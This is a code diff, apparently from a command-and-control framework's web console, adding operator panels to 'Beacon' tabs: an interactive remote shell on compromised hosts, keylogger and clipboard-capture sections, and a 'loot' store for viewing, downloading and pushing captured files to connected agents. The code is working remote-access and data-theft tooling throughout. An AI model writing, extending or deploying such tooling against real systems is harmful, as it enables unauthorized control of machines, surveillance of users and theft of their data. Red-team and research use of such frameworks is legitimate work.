+    row.appendChild(elb("button", "save capture to loot", "", function () {
+      saveTextToLoot(a.id, "clipboard", entries.join("\n\n"), st);
+    }));
+    renderLog();
+    s.appendChild(row); s.appendChild(st); s.appendChild(log);
+    return s;
+  }
+
+  // One session watch at a time: the id rides the meta of the first
+  // task.output event (appendFeed hands it here), which task.get never
+  // carries -- the same channel the CLI's wait_for_session_id uses.
+  var sessionWatch = null;
+
+  function sessionSection(a) {
+    var s = toolSection("interactive shell");
+    var out = el("pre", "", "out");
+    out.style.display = "none";
+    out.style.maxHeight = "280px"; out.style.overflow = "auto"; out.style.whiteSpace = "pre-wrap";
+    var st = toolStatus("a live shell on the host; whatever it prints streams here as it runs");
+    var cmdIn = toolInput("shell (blank = OS default)");
+    var lineIn = toolInput("type a line, Enter sends");
+    var state = { tid: null, sid: "", seen: 0, watching: false, timer: null };
+    function refreshOnce() {
+      return taskGet(state.tid).then(function (r) {
+        if (r.text && r.text.length > state.seen) {
+          out.textContent += r.text.slice(state.seen);
+          state.seen = r.text.length;
+          out.scrollTop = out.scrollHeight;
+        }
+        return ["done", "failed", "dead", "error"].indexOf(r.state) >= 0 ? r.state : "";
+      });
+    }
+    function refreshLoop() {
+      if (!state.watching) { return; }
+      refreshOnce().then(function (end) {
+        if (end) {
+          state.watching = false; state.sid = "";
+          if (sessionWatch && sessionWatch.tid === state.tid) { sessionWatch = null; }
+          st.textContent = "session ended (" + end + ")";
+          return;
+        }
+        if (state.watching) { state.timer = setTimeout(refreshLoop, 1500); }
+      }).catch(function () {
+        if (state.watching) { state.timer = setTimeout(refreshLoop, 1500); }
+      });
+    }
+    function open() {
+      if (state.sid || state.watching) { st.textContent = "a session is already open here"; return; }
+      state.watching = true;
+      out.style.display = "block"; out.textContent = "";
+      st.textContent = "opening…";
+      taskSubmit(a, "session.open", { cmd: cmdIn.value.trim() }).then(function (tid) {
+        state.tid = tid; state.seen = 0;
+        sessionWatch = {
+          tid: tid, sid: "",
+          onSid: function (sid) {
+            state.sid = sid;
+            st.textContent = "session " + sid + " open · task " + tid;
+            refreshLoop();
+          }
+        };
+        var waited = 0;
+        function check() {
+          if (state.sid) { return; }
+          waited += 1000;
+          if (waited > 30000) {
+            state.watching = false;
+            if (sessionWatch && sessionWatch.tid === tid) { sessionWatch = null; }
+            refreshOnce().then(function (end) {
+              st.textContent = "no session id arrived" + (end ? " (the open task " + end + ")" : "") +
+                " — the live stream may be down, or the shell refused to start";
+            }).catch(function () {
+              st.textContent = "no session id arrived — the live stream may be down, or the shell refused to start";
+            });
+            return;
+          }
+          setTimeout(check, 1000);
+        }
+        setTimeout(check, 1000);
+      }).catch(function (err) {
+        state.watching = false;
+        st.textContent = "error: " + err.message;
+      });
+    }
+    function sendLine() {
+      if (!state.sid) { st.textContent = "no session open"; return; }
+      var line = lineIn.value;
+      var data = encText(line + "\n");
+      out.textContent += "❯ " + line + "\n";
+      lineIn.value = "";
+      runTask(a, "session.input", {
+        session: state.sid, data: { base64: b64encode(data), bytes: data.length }
+      }).catch(function (err) { st.textContent = "send failed: " + err.message; });
+    }
+    lineIn.addEventListener("keydown", function (ev) { if (ev && ev.key === "Enter") { sendLine(); } });
+    function close() {
+      if (!state.sid) { st.textContent = "no session open"; return; }
+      runTask(a, "session.close", { session: state.sid }).then(function () {
+        st.textContent = "close sent — the final output lands in a moment";
+      }).catch(function (err) { st.textContent = "error: " + err.message; });
+    }
+    var row = toolRow();
+    row.appendChild(cmdIn);
+    row.appendChild(elb("button", "open session", "", open));
+    row.appendChild(elb("button", "close session", "", close));
+    var row2 = toolRow();
+    row2.appendChild(lineIn);
+    row2.appendChild(elb("button", "send line", "", sendLine));
+    s.appendChild(row); s.appendChild(row2); s.appendChild(st); s.appendChild(out);
+    return s;
+  }
+
+  function addToolsToBeacon(a, pane) {
+    pane.appendChild(procsSection(a));
+    pane.appendChild(filesSection(a));
+    pane.appendChild(shellSection(a));
+    pane.appendChild(screenSection(a));
+    pane.appendChild(registrySection(a));
+    pane.appendChild(reconSection(a));
+    pane.appendChild(keylogSection(a));
+    pane.appendChild(clipboardSection(a));
+    pane.appendChild(sessionSection(a));
+  }
+
+  // ---- the loot pane ------------------------------------------------------
+
+  var lootRows = null;
+
+  function lootState(text) {
+    var st = document.getElementById("lootState");
+    if (st) { st.textContent = text; }
+  }
+
+  function confirmAct(text) {
+    try {
+      if (typeof window !== "undefined" && typeof window.confirm === "function") {
+        return window.confirm(text);
+      }
+    } catch (e) { /* a browser without confirm still acts */ }
+    return true;
+  }
+
+  function refreshLoot() {
+    var box = document.getElementById("lootTable");
+    lootState("reading the store…");
+    return rpc("artifact.list", {}).then(function (d) {
+      lootRows = (d && d.artifacts) || [];
+      lootState(lootRows.length + " artifacts in the store");
+      renderLoot();
+    }).catch(function (err) {
+      lootState("error: " + err.message);
+      if (box) {
+        clearNode(box);
+        box.appendChild(el("div", "error: " + err.message, "note"));
+      }
+    });
+  }
+
+  function renderLoot() {
+    var box = document.getElementById("lootTable");
+    if (!box) { return; }
+    clearNode(box);
+    if (lootRows === null) { return; }
+    if (!lootRows.length) {
+      box.appendChild(el("div", "the store is empty — loot lands here when an operator pulls a file or a dump into it", "dim"));
+      return;
+    }
+    var filterEl = document.getElementById("lootFilter");
+    var filter = filterEl ? String(filterEl.value || "").toLowerCase() : "";
+    var t = el("table");
+    var head = el("tr");
+    ["name", "size", "sha256", "created", ""].forEach(function (h) { head.appendChild(el("th", h)); });
+    t.appendChild(head);
+    lootRows.forEach(function (a) {
+      if (filter && String(a.name).toLowerCase().indexOf(filter) < 0) { return; }
+      var tr = el("tr");
+      tr.appendChild(el("td", a.name));
+      tr.appendChild(el("td", humanSize(a.size || 0)));
+      tr.appendChild(el("td", String(a.sha256 || "").slice(0, 12) + "…"));
+      tr.appendChild(el("td", a.created || "—"));
+      var td = el("td");
+      td.appendChild(elb("button", "view", "", function () { showArtifact(a); }));
+      td.appendChild(elb("button", "download", "", function () { downloadArtifact(a); }));
+      td.appendChild(elb("button", "verify", "", function () { verifyArtifact(a); }));
+      td.appendChild(elb("button", "push", "", function () { pushArtifact(a); }));
+      td.appendChild(elb("button", "remove", "", function () { removeArtifact(a); }));
+      tr.appendChild(td);
+      t.appendChild(tr);
+    });
+    box.appendChild(t);
+  }
+
+  function artifactBytes(a) {
+    return rpc("artifact.get", { name: a.name }).then(function (d) {
+      var dd = d && d.data;
+      if (typeof dd === "string") { return b64decode(dd); }
+      if (dd && typeof dd === "object") {
+        if (dd.base64) { return b64decode(dd.base64); }
+        if (dd.data && typeof dd.data === "string") { return b64decode(dd.data); }
+        if (dd.data && dd.data.base64) { return b64decode(dd.data.base64); }
+      }
+      return null;
+    });
+  }
+
+  function showArtifact(a) {
+    var prev = document.getElementById("lootPrev");
+    if (!prev) { return; }
+    clearNode(prev);
+    prev.appendChild(el("div", "reading " + a.name + "…", "dim"));
+    artifactBytes(a).then(function (bytes) {
+      clearNode(prev);
+      var head = el("div", null, "toolsec");
+      head.appendChild(el("h4", a.name, "tooltitle"));
+      head.appendChild(el("div", humanSize(a.size || 0) + " · sha256 " + String(a.sha256 || "").slice(0, 16) + "…", "dim"));
+      if (bytes) {
+        var url = imageUrl(bytes);
+        if (url) {
+          var img = document.createElement("img");
+          img.src = url; img.alt = a.name; img.style.maxWidth = "100%";
+          head.appendChild(img);
+        } else {
+          var pre = el("pre", decText(bytes.subarray(0, 20000)), "out");
+          pre.style.display = "block";
+          head.appendChild(pre);
+        }
+      } else {
+        head.appendChild(el("div", "the store answered without bytes (chunked read?)", "dim"));
+      }
+      prev.appendChild(head);
+    }).catch(function (err) {
+      clearNode(prev);
+      prev.appendChild(el("div", "error: " + err.message, "note"));
+    });
+  }
+
+  function downloadArtifact(a) {
+    lootState("downloading " + a.name + "…");
+    artifactBytes(a).then(function (bytes) {
+      if (!bytes) { throw new Error("the answer carried no bytes"); }
+      var url = URL.createObjectURL(new Blob([bytes]));
+      var link = document.createElement("a");
+      link.href = url; link.download = baseName(a.name);
+      document.body.appendChild(link); link.click(); link.remove();
+      setTimeout(function () { URL.revokeObjectURL(url); }, 4000);
+      lootState("saved " + baseName(a.name) + " (" + humanSize(bytes.length) + ")");
+    }).catch(function (err) { lootState("error: " + err.message); });
+  }
+
+  function verifyArtifact(a) {
+    lootState("verifying…");
+    rpc("artifact.verify", { name: a.name }).then(function (d) {
+      lootState("verify " + a.name + ": " + JSON.stringify(d || {}).slice(0, 160));
+    }).catch(function (err) { lootState("error: " + err.message); });
+  }
+
+  function removeArtifact(a) {
+    if (!confirmAct("Remove " + a.name + " from the store?")) { return; }
+    rpc("artifact.remove", { name: a.name }).then(function () {
+      lootState("removed " + a.name);
+      refreshLoot();
+    }).catch(function (err) { lootState("error: " + err.message); });
+  }
+
+  function pushArtifact(a) {
+    var prev = document.getElementById("lootPrev");
+    if (!prev) { return; }
+    clearNode(prev);
+    var sel = document.createElement("select");
+    (currentAgents || []).forEach(function (x) {
+      var o = document.createElement("option");
+      o.value = x.id || "";
+      o.textContent = (x.id || "?") + " · " + (x.host || "?");
+      sel.appendChild(o);
+    });
+    var pathIn = toolInput("/tmp/" + a.name + " (blank = server default)");
+    var st = el("span", (currentAgents && currentAgents.length) ? "" : "no agents connected", "dim");
+    var head = el("div", null, "toolsec");
+    head.appendChild(el("h4", "push " + a.name + " to a host", "tooltitle"));
+    var row = toolRow();
+    row.appendChild(el("span", "agent", "dim"));
+    row.appendChild(sel);
+    row.appendChild(el("span", "path", "dim"));
+    row.appendChild(pathIn);
+    row.appendChild(elb("button", "push it", "", function () {
+      if (!sel.value) { st.textContent = "no agent selected"; return; }
+      st.textContent = "pushing…";
+      rpc("artifact.push", { name: a.name, agent: sel.value, path: pathIn.value.trim() })
+        .then(function (d) { st.textContent = "push queued: " + JSON.stringify(d || {}).slice(0, 160); })
+        .catch(function (err) { st.textContent = "error: " + err.message; });
+    }));
+    row.appendChild(st);
+    head.appendChild(row);
+    prev.appendChild(head);
+  }
+
+  var lootRefreshBtn = document.getElementById("lootRefresh");
+  if (lootRefreshBtn) {
+    lootRefreshBtn.addEventListener("click", function () { refreshLoot(); });
+  }
+  var lootFilterEl = document.getElementById("lootFilter");
+  if (lootFilterEl) {
+    lootFilterEl.addEventListener("input", function () { renderLoot(); });
+  }
+
   function openBeaconTab(a) {
     if (!beaconPanes[a.id]) {
       var pane = el("div", null, "dockpane beaconpane");
@@ -2005,6 +3089,7 @@
       if (host) { host.appendChild(pane); }
       beaconPanes[a.id] = pane;
       beaconOuts[a.id] = out;
+      addToolsToBeacon(a, pane);
       beaconTabIds.push(a.id);
       var tab = elb("button", "Beacon " + (a.host || a.id) + "@" + (a.pid || "?"),
         "dtab beacon", function () { activateBeacon(a.id); });
@@ -2125,6 +3210,7 @@
     else if (act === "view-team") { activatePane("team"); }
     else if (act === "view-work") { activatePane("work"); }
     else if (act === "view-rpc" || act === "adv-rpc") { activatePane("rpc"); }
+    else if (act === "view-loot") { activatePane("loot"); refreshLoot(); }
     else if (act === "toggle-online") {
       onlineOnly = !onlineOnly;
       renderAgentRows(visibleAgents());
